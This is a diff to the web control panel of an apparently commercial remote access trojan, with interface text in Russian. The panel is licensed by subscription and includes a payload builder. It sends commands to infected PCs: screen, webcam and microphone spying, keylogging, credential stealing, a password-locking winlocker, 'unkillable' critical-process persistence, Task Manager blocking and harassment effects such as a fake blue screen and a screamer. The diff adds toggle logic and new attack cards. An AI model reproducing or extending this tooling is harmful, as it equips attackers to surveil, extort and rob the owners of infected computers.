@@ -189,16 +189,16 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     </div>
     
     <div class="sidebar-title">инструменты</div>
-    <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>эффекты</span><span class="count">17</span></div>
-    <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>винлокер</span><span class="count">1</span></div>
-    <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>компьютер</span><span class="count">6</span></div>
-    <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>приколы</span><span class="count">?</span></div>
+    <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>эффекты</span><span class="count" id="count-effects">17</span></div>
+    <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>винлокер</span><span class="count" id="count-locker">1</span></div>
+    <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>компьютер</span><span class="count" id="count-comp">6</span></div>
+    <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>приколы</span><span class="count" id="count-pranks">?</span></div>
     
     <div class="sidebar-title">система</div>
-    <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>защита</span><span class="count">3</span></div>
+    <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>защита</span><span class="count" id="count-protect">3</span></div>
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>файлы</span><span class="count">-</span></div>
-    <div class="side-item" onclick="openWindow('stealer'); setSideActive(this)"><span>стиллер</span><span class="count">1</span></div>
-    <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>кейлоггер</span><span class="count">1</span></div>
+    <div class="side-item" onclick="openWindow('stealer'); setSideActive(this)"><span>стиллер</span><span class="count" id="count-stealer">1</span></div>
+    <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>кейлоггер</span><span class="count" id="count-keylogger">1</span></div>
 
     <div class="sidebar-footer">
       1 — юзеры · 2-9 — панели<br>
@@ -209,10 +209,10 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <!-- CENTER VIEWER -->
   <div class="center-area">
     <div class="center-toolbar">
-      <button class="btn-sm active" onclick="safeCmd('admin_on', this)">управление вкл</button>
+      <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin_on')">управление вкл</button>
       <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">микрофон выкл</button>
-      <button class="btn-sm" onclick="safeCmd('sound_on', this)">звук пк выкл</button>
-      <button class="btn-sm" onclick="toggleCam()">📷 Камера</button>
+      <button class="btn-sm" id="btn-sound" onclick="toggleBtn(this, 'sound_on')">звук пк выкл</button>
+      <button class="btn-sm" id="btn-cam" onclick="toggleCam(this)">📷 Камера</button>
       
       <button class="btn-sm" onclick="startStream()">старт</button>
       <button class="btn-sm" onclick="stopStream()">стоп</button>
@@ -258,6 +258,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
+<!-- USERS WINDOW -->
 <div class="win" id="win-users" style="display:none;">
   <div class="titlebar"><span class="t-text">User list</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -277,6 +278,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- BUILDER WINDOW -->
 <div class="win" id="win-build" style="display:none;">
   <div class="titlebar"><span class="t-text">Builder</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -318,7 +320,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- Винлокер -->
+<!-- LOCKER WINDOW -->
 <div class="win" id="win-locker" style="display:none;">
   <div class="titlebar"><span class="t-text">Винлокер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -343,6 +345,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- FORUM WINDOW -->
 <div class="win" id="win-forum" style="display:none;">
   <div class="titlebar"><span class="t-text">Forum / Info</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -361,6 +364,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- KEYS WINDOW -->
 <div class="win" id="win-keys" style="display:none;">
   <div class="titlebar"><span class="t-text">Licenses</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -383,6 +387,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- PROFILE WINDOW -->
 <div class="win" id="win-profile" style="display:none;">
   <div class="titlebar"><span class="t-text">Settings</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -426,6 +431,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- SUBSCRIPTIONS WINDOW -->
 <div class="win" id="win-subs" style="display:none;">
   <div class="titlebar"><span class="t-text">Subscriptions</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -448,7 +454,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- EFFECTS (Полностью по скринам) -->
+<!-- EFFECTS WINDOW -->
 <div class="win" id="win-effects" style="display:none;">
   <div class="titlebar"><span class="t-text">Эффекты</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -459,12 +465,12 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
         <div class="effect-title">курсор двигается в обратную сторону — как в зеркале.</div>
         <label>режим</label>
         <select><option>зеркало (x и y)</option></select>
-        <button onclick="sendCmd('effect_mirror')">зеркало выкл</button>
+        <button onclick="toggleEffect(this, 'effect_mirror')">зеркало выкл</button>
       </div>
       <div class="effect-card">
         <div class="effect-title">курсор-хаос</div>
         <div class="effect-desc">курсор начинает жить своей жизнью.</div>
-        <button onclick="sendCmd('effect_chaos_cursor')">бешеный курсор выкл</button>
+        <button onclick="toggleEffect(this, 'effect_chaos_cursor')">бешеный курсор выкл</button>
       </div>
       <div class="effect-card">
         <div class="effect-title">синий экран</div>
@@ -557,13 +563,13 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <div class="effect-card">
         <div class="effect-title">инверсия кнопок мыши</div>
         <div class="effect-desc">левая и правая кнопки меняются местами.</div>
-        <button onclick="sendCmd('effect_mouse_swap')">кнопки наоборот выкл</button>
+        <button onclick="toggleEffect(this, 'effect_mouse_swap')">кнопки наоборот выкл</button>
       </div>
     </div>
   </div>
 </div>
 
-<!-- PROTECT -->
+<!-- PROTECT WINDOW -->
 <div class="win" id="win-protect" style="display:none;">
   <div class="titlebar"><span class="t-text">Защита</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -572,12 +578,17 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <div class="effect-card">
       <div class="effect-title">режим неубиваемости</div>
       <div class="effect-desc">автозапуск + вотчдог + критичный процесс.</div>
-      <button onclick="sendCmd('make_critical')">неубиваемость выкл</button>
+      <button onclick="toggleEffect(this, 'make_critical')">неубиваемость выкл</button>
     </div>
     <div class="effect-card">
       <div class="effect-title">диспетчер задач</div>
       <div class="effect-desc">блокирует taskmgr и process explorer.</div>
-      <button onclick="sendCmd('disable_taskmgr')">блокировка выкл</button>
+      <button onclick="toggleEffect(this, 'disable_taskmgr')">блокировка выкл</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">разблокировать диспетчер</div>
+      <div class="effect-desc">снимает блокировку с диспетчера задач.</div>
+      <button class="danger" onclick="sendCmd('enable_taskmgr')">разблокировать</button>
     </div>
     <div class="effect-card">
       <div class="effect-title">убить ратку</div>
@@ -587,7 +598,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- COMP -->
+<!-- COMP WINDOW -->
 <div class="win" id="win-comp" style="display:none;">
   <div class="titlebar"><span class="t-text">Компьютер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -620,7 +631,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- KEYLOGGER -->
+<!-- KEYLOGGER WINDOW -->
 <div class="win" id="win-keylogger" style="display:none;">
   <div class="titlebar"><span class="t-text">Кейлоггер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -640,7 +651,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- STEALER -->
+<!-- STEALER WINDOW -->
 <div class="win" id="win-stealer" style="display:none;">
   <div class="titlebar"><span class="t-text">Стиллер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -666,7 +677,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- FILES -->
+<!-- FILES WINDOW -->
 <div class="win" id="win-files" style="display:none;">
   <div class="titlebar"><span class="t-text">Файлы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -689,8 +700,20 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- STUBS -->
-<div class="win" id="win-pranks" style="display:none;"><div class="titlebar"><span class="t-text">Приколы</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div><div class="win-body"><p>Раздел в разработке...</p></div></div>
+<!-- PRANKS WINDOW -->
+<div class="win" id="win-pranks" style="display:none;">
+  <div class="titlebar"><span class="t-text">Приколы</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <div class="effect-card">
+      <div class="effect-title">Скример</div>
+      <div class="effect-desc">Внезапно появляется страшная картинка на весь экран со звуком.</div>
+      <button class="danger" onclick="sendCmd('prank_screamer')">Включить скример</button>
+    </div>
+    <p style="margin-top:10px;">Раздел в разработке...</p>
+  </div>
+</div>
 
 <!-- Modals -->
 <div id="accountsModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
@@ -724,12 +747,31 @@ function escapeHtml(s){
   });
 }
 
+// Подсчет функций в окнах для сайдбара
+function updateCounts(){
+  var effectsCount = document.querySelectorAll('#win-effects .effect-card').length;
+  var compCount = document.querySelectorAll('#win-comp .xp-btn').length;
+  var protectCount = document.querySelectorAll('#win-protect .effect-card').length;
+  var lockerCount = document.querySelectorAll('#win-locker .xp-btn').length; // примерно
+  var stealerCount = document.querySelectorAll('#win-stealer .xp-btn').length;
+  var keyloggerCount = document.querySelectorAll('#win-keylogger .xp-btn').length;
+  var pranksCount = document.querySelectorAll('#win-pranks .effect-card').length;
+
+  setText('count-effects', effectsCount);
+  setText('count-comp', compCount);
+  setText('count-protect', protectCount);
+  setText('count-locker', lockerCount);
+  setText('count-stealer', stealerCount);
+  setText('count-keylogger', keyloggerCount);
+  setText('count-pranks', pranksCount > 0 ? pranksCount : '?');
+}
+
 /* ---------- state ---------- */
 var ws = null;
 var currentClient = null;
 var meUsername = 'local';
 var meRole = 'user';
-var meSub = null; // Данные о подписке
+var meSub = null;
 var lastClientsData = [];
 var clientFilter = 'online';
 var pendingFrameOwner = {};
@@ -746,6 +788,17 @@ var fpsInterval = null;
 var lastFrameTime = 0;
 var frameCount = 0;
 var currentFps = 0;
+
+// Состояния кнопок (вкл/выкл)
+var btnStates = {
+    'admin_on': true,
+    'sound_on': false,
+    'effect_mirror': false,
+    'effect_chaos_cursor': false,
+    'effect_mouse_swap': false,
+    'make_critical': false,
+    'disable_taskmgr': false
+};
 
 function isOnline(c){
   return c.online === true || c.online === 1 || c.online === '1' ||
@@ -848,6 +901,41 @@ document.querySelectorAll('.win').forEach(function(win){
   if (x) x.onclick = function(e){ e.stopPropagation(); win.classList.toggle('maximized'); };
 });
 
+/* ---------- toggle logic ---------- */
+window.toggleBtn = function(btn, cmdKey){
+  if (!requireClient()) return;
+  var isActive = btn.classList.contains('active');
+  var baseCmd = cmdKey;
+  var cmd = isActive ? baseCmd.replace('_on', '_off') : baseCmd; // Например admin_on / admin_off
+  
+  if (wsSend({ action:'command', client_id:currentClient, cmd:cmd })) {
+    if (!isActive) {
+        btn.classList.add('active');
+        btn.innerText = btn.innerText.replace('выкл', 'вкл');
+    } else {
+        btn.classList.remove('active');
+        btn.innerText = btn.innerText.replace('вкл', 'выкл');
+    }
+  }
+};
+
+window.toggleEffect = function(btn, cmdKey){
+  if (!requireClient()) return;
+  var isActive = btn.classList.contains('active');
+  // Для эффектов, которые просто отправляют команду
+  var cmd = isActive ? cmdKey + '_off' : cmdKey;
+  
+  if (wsSend({ action:'command', client_id:currentClient, cmd:cmd })) {
+    if (!isActive) {
+        btn.classList.add('active');
+        btn.innerText = btn.innerText.replace('выкл', 'вкл');
+    } else {
+        btn.classList.remove('active');
+        btn.innerText = btn.innerText.replace('вкл', 'выкл');
+    }
+  }
+};
+
 /* ---------- theme ---------- */
 window.updateGradientPreview = function(){
   var c1 = ($('gradColor1') || {}).value || '#4a9eff';
@@ -913,13 +1001,12 @@ function initAuth(){
       }
       setText('pSub', subText);
 
-      // Проверка подписки (Блокировка)
       if (meRole !== 'admin' && (!meSub || new Date(meSub) < new Date())) {
         var container = document.querySelector('.main-container');
         var warning = document.createElement('div');
         warning.className = 'warning-block';
         warning.innerHTML = 'У вас нет активной подписки!<br>Пожалуйста, активируйте ключ в разделе профиля.';
-        container.style.display = 'none'; // Скрываем рабочий стол
+        container.style.display = 'none';
         document.body.appendChild(warning);
       } else {
         if (meRole === 'admin') {
@@ -992,7 +1079,6 @@ function connectWs(){
   }
 }
 
-// FPS Counter logic
 function updateFpsDisplay() {
     var now = Date.now();
     if (now - lastFrameTime >= 1000) {
@@ -1015,8 +1101,6 @@ function handleBlob(blob){
       img.style.display = 'block';
     }
     var ns = $('noSignal'); if (ns) ns.style.display = 'none';
-    
-    // FPS Counter
     frameCount++;
     updateFpsDisplay();
     return;
@@ -1122,15 +1206,24 @@ window.sendLocker = function(){
   var txt = $('lock_text') ? $('lock_text').value : 'Заблокировано';
   sendCmd('lock_pc ' + pwd + '|||' + txt);
 };
-window.toggleCam = function() {
+window.toggleCam = function(btn) {
+    if (!currentClient) { alert('Сначала выбери ПК.'); return; }
     var win = $('win-cam');
-    if (win.style.display === 'none') {
+    var isActive = btn.classList.contains('active');
+    
+    if (!isActive) {
+        // Включаем
+        btn.classList.add('active');
+        btn.innerText = '📷 Камера вкл';
         win.style.display = 'flex';
         win.style.top = '100px';
         win.style.left = '100px';
         bringToFront(win);
         sendCmd('webcam_on');
     } else {
+        // Выключаем
+        btn.classList.remove('active');
+        btn.innerText = '📷 Камера';
         win.style.display = 'none';
         sendCmd('webcam_off');
     }
@@ -1151,13 +1244,11 @@ window.toggleMic = function(btn){
   }
   
   if (isMicPlaying) {
-      // ВЫКЛЮЧАЕМ
       isMicPlaying = false;
       if (audioCtx.state === 'running') audioCtx.suspend();
       wsSend({ action:'command', client_id:currentClient, cmd:'stop_mic' });
       if (btn) { btn.classList.remove('active'); btn.innerText = 'микрофон выкл'; }
   } else {
-      // ВКЛЮЧАЕМ
       if (audioCtx.state === 'suspended') audioCtx.resume();
       isMicPlaying = true;
       wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
@@ -1206,6 +1297,8 @@ function renderClients(clients){
     sideItem.onclick = function(){ selectClient(c.id, c.name); };
     rightList.appendChild(sideItem);
   });
+  
+  updateCounts(); // Обновляем счетчики
 }
 window.filterClientList = function(){
   var q = ($('searchClient') || {}).value; q = q ? q.toLowerCase() : '';
@@ -1229,7 +1322,7 @@ window.selectClient = function(id, name){
   }
   currentClient = id;
   pendingFrameOwner = {}; pendingMicOwner = {}; pendingCamOwner = {};
-  frameCount = 0; lastFrameTime = Date.now(); // Сброс FPS
+  frameCount = 0; lastFrameTime = Date.now();
   setText('targetName', name || id);
   setText('comp_target', name || id);
   var img = $('screenImg');
@@ -1499,6 +1592,7 @@ window.createNewThread = function(){
   } catch(e){}
 
   initAuth();
+  updateCounts(); // Инициализация счетчиков
 })();
 
 window.addEventListener('error', function(e){
